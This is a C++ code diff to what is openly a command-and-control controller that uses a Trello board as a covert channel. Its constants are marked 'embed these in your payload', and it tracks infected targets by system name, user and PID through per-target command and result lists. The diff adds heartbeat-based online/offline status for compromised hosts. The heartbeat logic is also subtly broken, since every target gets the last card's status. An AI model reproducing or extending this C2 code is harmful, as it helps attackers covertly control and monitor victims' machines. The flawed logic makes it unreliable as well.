@@ -6,10 +6,11 @@
 #include <thread>
 #include <chrono>
 #include <algorithm>
-#include <sstream>
-#include <iomanip>
 #include <cctype>
 #include <map>
+#include <ctime>      // for time_t, time(), tm, gmtime, etc.
+#include <sstream>    // for std::istringstream
+#include <iomanip>    // for std::get_time
 
 // --- Configuration (embed these in your payload) ---
 
@@ -23,6 +24,8 @@ const std::string BOARD_ID = "6a6ca45a299da9a935611c82";
 const std::string STATUS_LIST_ID = "6a6ca4a36f0fdda9c3e26595";
 // RESULTS_LIST_ID: this is the ID of the list where you will fetch results
 const std::string RESULTS_LIST_ID  = "6a7590bd3bc472c4c06ab974";
+// HEARTBEAT_TIMEOUT: this is the time in seconds after which a target is considered offline
+const int HEARTBEAT_TIMEOUT = 60;
 
 // ------------------------------------------------------------
 // 1. Target structure and global map
@@ -33,6 +36,8 @@ struct Target {
     std::string pid;
     std::string cmdListId;
     std::string resListId;
+    std::string activeStatus;
+    std::string lastHeartbeat;
 };
 
 // Target map: key = "SystemName|UserName|PID", value = Target struct
@@ -204,6 +209,8 @@ void CheckForNewRegistrations() {
 }
 
 void DiscoverExistingTargets() {
+    std::string activeStatus;
+    std::string lastHeartbeat;
     std::string boardPath = "/1/boards/" + BOARD_ID + "/lists";
     std::wstring wBoardPath = BuildPath(boardPath);
     std::string listsJson = HttpGet(L"api.trello.com", wBoardPath.c_str());
@@ -215,17 +222,31 @@ void DiscoverExistingTargets() {
     auto ids   = JsonExtractArrayStrings(listsJson, "id");
     auto names = JsonExtractArrayStrings(listsJson, "name");
 
-    // ----- Step 1: Fetch all status cards from STATUS_LIST_ID -----
-    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open";
+    // ----- Step 1: Fetch all status cards with dateLastActivity -----
+    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open&fields=name,desc,dateLastActivity";
     std::wstring wStatusListPath = BuildPath(statusListPath);
     std::string statusCardsJson = HttpGet(L"api.trello.com", wStatusListPath.c_str());
+
     std::vector<std::string> activeTargetKeys;
+    std::vector<std::string> activeTargetDates;
+    std::vector<std::string> activeTargetDescs;
+
     if (!statusCardsJson.empty()) {
         auto statusCardNames = JsonExtractArrayStrings(statusCardsJson, "name");
-        auto statusCardDescs = JsonExtractArrayStrings(statusCardsJson, "desc");
+        auto statusCardDates = JsonExtractArrayStrings(statusCardsJson, "dateLastActivity");
+
+        time_t now = time(nullptr);
         for (size_t i = 0; i < statusCardNames.size(); ++i) {
-            // Card name is exactly the targetKey ("SystemName|UserName|PID")
+            time_t lastActivity = ParseTrelloDate(statusCardDates[i]);
+            if (lastActivity == 0 || (now - lastActivity) > HEARTBEAT_TIMEOUT) {
+                activeStatus = "Offline";
+                lastHeartbeat = FormatUtcTime(lastActivity);
+            } else {
+                activeStatus = "Online";
+                lastHeartbeat = FormatUtcTime(lastActivity);
+            }
             activeTargetKeys.push_back(statusCardNames[i]);
+            activeTargetDates.push_back(lastHeartbeat);
         }
     }
 
@@ -235,7 +256,7 @@ void DiscoverExistingTargets() {
         size_t pos = name.rfind(":Commands");
         if (pos == std::string::npos || pos == 0) continue;
 
-        std::string baseName = name.substr(0, pos);   // e.g., "ABDULLAH:abdul:11836"
+        std::string baseName = name.substr(0, pos);
         // Find matching Results list
         std::string resListName = baseName + ":Results";
         std::string resListId;
@@ -257,21 +278,24 @@ void DiscoverExistingTargets() {
         std::string pid      = baseName.substr(second + 1);
         std::string targetKey = sysName + "|" + userName + "|" + pid;
 
-        // ----- Only add to targets if this targetKey is in the active list -----
+        // Find this target in the active list
         auto it = std::find(activeTargetKeys.begin(), activeTargetKeys.end(), targetKey);
-        if (it == activeTargetKeys.end()) continue;   // skip offline targets
+        if (it == activeTargetKeys.end()) continue;   // not alive
 
-        // std::distance calculates how many elements are between the beginning of the vector and the iterator it
-        size_t index = std::distance(activeTargetKeys.begin(), it);
+        size_t idx = std::distance(activeTargetKeys.begin(), it);
         Target t;
         t.systemName = sysName;
         t.userName   = userName;
         t.pid        = pid;
         t.cmdListId  = ids[i];
         t.resListId  = resListId;
+        t.activeStatus = activeStatus;
+        t.lastHeartbeat = lastHeartbeat;
         targets[targetKey] = t;
 
-        std::cout << "[*] Active target: " << targetKey << std::endl;
+        std::cout << "[*] Active target: " << targetKey
+                  << " (status: " << t.activeStatus << ")"
+                  << " (last heartbeat: " << t.lastHeartbeat << ")\n";
     }
 
     std::cout << "[*] Total active targets: " << targets.size() << std::endl;
@@ -337,7 +361,7 @@ int main() {
 
     // Also check for any new registrations right now
 
-    // CheckForNewRegistrations();
+    //CheckForNewRegistrations();
     DiscoverExistingTargets();
     return 0;
 }
